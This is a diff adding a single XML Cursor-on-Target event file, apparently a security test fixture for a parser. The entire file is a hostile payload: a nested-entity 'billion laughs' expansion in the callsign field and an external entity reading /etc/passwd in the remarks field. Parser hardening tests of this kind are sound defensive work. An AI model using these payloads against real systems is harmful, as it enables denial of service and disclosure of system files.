@@ -1,0 +1,16 @@
+<?xml version="1.0"?>
+<!DOCTYPE events [
+ <!ENTITY a "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa">
+ <!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">
+ <!ENTITY c "&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;">
+ <!ENTITY d "&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;">
+ <!ENTITY e "&d;&d;&d;&d;&d;&d;&d;&d;&d;&d;">
+ <!ENTITY f "&e;&e;&e;&e;&e;&e;&e;&e;&e;&e;">
+ <!ENTITY g "&f;&f;&f;&f;&f;&f;&f;&f;&f;&f;">
+ <!ENTITY h "&g;&g;&g;&g;&g;&g;&g;&g;&g;&g;">
+ <!ENTITY i "&h;&h;&h;&h;&h;&h;&h;&h;&h;&h;">
+ <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<events>
+<event version="2.0" uid="bomb-1" type="a-h-G-U-C" time="2026-12-03T00:00:00Z"><point lat="10" lon="10"/><detail><contact callsign="&i;"/><remarks>&xxe;</remarks></detail></event>
+</events>
